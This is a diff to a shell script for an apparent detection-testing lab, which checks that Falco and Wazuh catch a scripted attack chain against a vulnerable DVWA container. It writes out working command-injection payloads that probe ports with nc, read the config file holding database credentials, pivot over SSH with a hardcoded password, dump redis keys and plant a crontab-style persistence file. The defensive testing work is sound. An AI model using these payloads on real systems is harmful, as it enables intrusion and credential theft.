@@ -20,17 +20,53 @@ STEPS="$OUT_DIR/steps.jsonl"
 vm_now() { limactl shell "$VM" -- date -u +%Y-%m-%dT%H:%M:%S.%3NZ; }
 marker() { limactl shell "$VM" -- openssl rand -hex 6; }
 
-# --- Falco cold-start gap: wait until the unit has been active >= 150s, bounded ---
+# --- Falco cold-start gap: wait until the unit has been active >= 150s, bounded;
+# fail closed (exit 1) rather than attack with a cold/absent sensor. ---
 # (Falco misses the first exec(s) in its first ~1-2 min; see task-4-report concerns.)
 echo "[s1] waiting for Falco to warm up (>=150s active)..."
+FALCO_WARM=0
 for _ in $(seq 1 24); do
-  mono_us=$(limactl shell "$VM" -- systemctl show falco -p ActiveEnterTimestampMonotonic --value)
-  uptime_s=$(limactl shell "$VM" -- cat /proc/uptime | awk '{print $1}')
-  active_s=$(awk -v u="$uptime_s" -v m="$mono_us" 'BEGIN{printf "%.0f", u - (m/1000000)}')
-  if [ "$active_s" -ge 150 ]; then echo "[s1] falco active ${active_s}s, proceeding"; break; fi
-  echo "[s1] falco active ${active_s}s, waiting 10s more"
+  state=$(limactl shell "$VM" -- systemctl is-active falco || true)
+  mono_us=$(limactl shell "$VM" -- systemctl show falco -p ActiveEnterTimestampMonotonic --value || echo 0)
+  # ActiveEnterTimestampMonotonic is 0 when the unit has never been active this
+  # boot; treating that as "fully warm" (uptime - 0) is the bug this guards against.
+  if [ "$state" = "active" ] && [ -n "$mono_us" ] && [ "$mono_us" != "0" ]; then
+    uptime_s=$(limactl shell "$VM" -- cat /proc/uptime | awk '{print $1}')
+    active_s=$(awk -v u="$uptime_s" -v m="$mono_us" 'BEGIN{printf "%.0f", u - (m/1000000)}')
+    if [ "$active_s" -ge 150 ]; then
+      echo "[s1] falco active ${active_s}s, proceeding"
+      FALCO_WARM=1
+      break
+    fi
+    echo "[s1] falco active ${active_s}s, waiting 10s more"
+  else
+    echo "[s1] falco not active yet (state=$state), waiting 10s more"
+  fi
   sleep 10
 done
+if [ "$FALCO_WARM" != 1 ]; then
+  echo "[s1] FAIL: falco never reached a warm active state within the timeout" >&2
+  exit 1
+fi
+
+# Positive canary: an uptime-based gate alone can't prove Falco is actually
+# emitting events (vs. just being systemd-active). Fire a throwaway exec on
+# gd-dvwa and confirm it shows up in Falco's own raw log before attacking for real.
+CANARY=$(marker)
+limactl shell "$VM" -- sudo docker exec gd-dvwa sh -c "echo falcocanary $CANARY" >/dev/null
+CANARY_SEEN=0
+for _ in $(seq 1 6); do
+  if limactl shell "$VM" -- sudo grep -q "falcocanary $CANARY" /var/log/falco/events.json 2>/dev/null; then
+    CANARY_SEEN=1
+    break
+  fi
+  sleep 5
+done
+if [ "$CANARY_SEEN" != 1 ]; then
+  echo "[s1] FAIL: falco did not log the warm-up canary; sensor not emitting" >&2
+  exit 1
+fi
+echo "[s1] falco canary observed, sensor is emitting"
 
 # --- DVWA bring-up: log in, create/reset the DB if needed, set security=low ---
 echo "[s1] logging into DVWA and ensuring DB + low security..."
@@ -60,42 +96,90 @@ inject() {
     http://gd-dvwa/vulnerabilities/exec/
 }
 
+# Set S1_SKIP_ATTACK=1 to record step windows without actually attacking, for
+# proving the detection test can't pass vacuously (see task-6-report.md). Not
+# used by a normal `make s1` run.
+SKIP_ATTACK="${S1_SKIP_ATTACK:-0}"
+
 run_step() {
-  local name="$1" payload="$2" assert_substr="$3" mk="$4"
+  # $1 name, $2 payload, $3 marker, $4.. required substrings (grep -qiF, each)
+  # that must appear in the HTTP response before the step counts as "ran".
+  local name="$1" payload="$2" mk="$3"; shift 3
   local start resp end
   start=$(vm_now)
-  resp=$(inject "$payload")
+  if [ "$SKIP_ATTACK" = 1 ]; then
+    resp=""
+  else
+    resp=$(inject "$payload")
+  fi
   end=$(vm_now)
-  if [ -n "$assert_substr" ] && ! printf '%s' "$resp" | grep -qi -- "$assert_substr"; then
-    echo "[s1] FAIL: step $name did not show expected output ('$assert_substr')" >&2
-    exit 1
+  if [ "$SKIP_ATTACK" != 1 ]; then
+    for substr in "$@"; do
+      if ! printf '%s' "$resp" | grep -qiF -- "$substr"; then
+        echo "[s1] FAIL: step $name did not show expected output ('$substr')" >&2
+        exit 1
+      fi
+    done
   fi
   printf '{"name":"%s","start":"%s","end":"%s","marker":"%s"}\n' "$name" "$start" "$end" "$mk" >> "$STEPS"
   echo "[s1] $name: $start -> $end (marker=$mk)"
 }
 
+require_file() {
+  # Post-check run directly via docker exec (not through the HTTP response):
+  # confirms the marker-bearing file the step wrote actually exists and is non-empty.
+  local container="$1" path="$2"
+  if [ "$SKIP_ATTACK" = 1 ]; then return 0; fi
+  if ! limactl shell "$VM" -- sudo docker exec "$container" test -s "$path"; then
+    echo "[s1] FAIL: expected file $path not found/empty in $container" >&2
+    exit 1
+  fi
+}
+
+settle() {
+  # Gap between steps: the Wazuh pipeline (Zeek log rotation/harvest, filebeat,
+  # auditd->ossec->filebeat) indexes events several seconds after they actually
+  # happen (observed ~1-10s). test_s1.py caps each step's detection window at
+  # the NEXT step's start, so without a real gap here that cap can arrive before
+  # this step's own event has even been indexed yet -- a false "missed" that has
+  # nothing to do with detection, just pipeline lag racing the next step's start.
+  if [ "$SKIP_ATTACK" = 1 ]; then return 0; fi
+  sleep 15
+}
+
 echo "[s1] initial_access (T1190): command injection spawns a shell on gd-dvwa"
 M=$(marker)
-run_step initial_access "127.0.0.1 ; echo marker $M" "marker $M" "$M"
+run_step initial_access "127.0.0.1 ; echo marker $M" "$M" "marker $M"
+settle
 
 echo "[s1] discovery (T1046): port probes to gd-internal hosts"
-run_step discovery "127.0.0.1 ; nc -z -w1 gd-redis 6379 ; nc -z -w1 gd-ssh 22 ; nc -z -w1 gd-postgres 5432" "PING 127.0.0.1" ""
+M=$(marker)
+# nc -z prints nothing on its own; && echo proves each probe actually connected.
+run_step discovery \
+  "127.0.0.1 ; nc -z -w1 gd-redis 6379 && echo probe $M 6379 ; nc -z -w1 gd-ssh 22 && echo probe $M 22 ; nc -z -w1 gd-postgres 5432 && echo probe $M 5432" \
+  "$M" "probe $M 6379" "probe $M 22" "probe $M 5432"
+settle
 
 echo "[s1] credential_access (T1552.001): read DVWA's config file"
 M=$(marker)
-run_step credential_access "127.0.0.1 ; cat /var/www/html/config/config.inc.php | tee /tmp/cred.$M" "db_password" "$M"
+run_step credential_access "127.0.0.1 ; cat /var/www/html/config/config.inc.php | tee /tmp/cred.$M" "$M" "db_password"
+require_file gd-dvwa "/tmp/cred.$M"
+settle
 
 echo "[s1] lateral_movement (T1021.004): sshpass into gd-ssh as labuser"
-run_step lateral_movement "127.0.0.1 ; sshpass -p labuser ssh ${SSH_OPTS[*]} labuser@gd-ssh whoami" "labuser" ""
+run_step lateral_movement "127.0.0.1 ; sshpass -p labuser ssh ${SSH_OPTS[*]} labuser@gd-ssh whoami" "" "labuser"
+settle
 
 echo "[s1] collection_redis (T1005): dump redis keys"
-run_step collection_redis "127.0.0.1 ; redis-cli -h gd-redis PING ; redis-cli -h gd-redis KEYS '*'" "PONG" ""
+run_step collection_redis "127.0.0.1 ; redis-cli -h gd-redis PING ; redis-cli -h gd-redis KEYS '*'" "" "PONG"
+settle
 
 echo "[s1] persistence (T1053.003): stage a crontab-style entry on gd-ssh"
 # gd-ssh has no cron/crontab binary (none of our pinned images install one; see
 # runbook), so the entry is written straight into a file the compromised labuser
 # account can write, via the same ssh pivot as lateral_movement.
 M=$(marker)
-run_step persistence "127.0.0.1 ; sshpass -p labuser ssh ${SSH_OPTS[*]} labuser@gd-ssh \"printf '%s\\n' '* * * * * true' | tee -a /home/labuser/crontab.$M\"" "* * * * * true" "$M"
+run_step persistence "127.0.0.1 ; sshpass -p labuser ssh ${SSH_OPTS[*]} labuser@gd-ssh \"printf '%s\\n' '* * * * * true' | tee -a /home/labuser/crontab.$M\"" "$M" "* * * * * true"
+require_file gd-ssh "/home/labuser/crontab.$M"
 
 echo "[s1] done. steps: $STEPS"
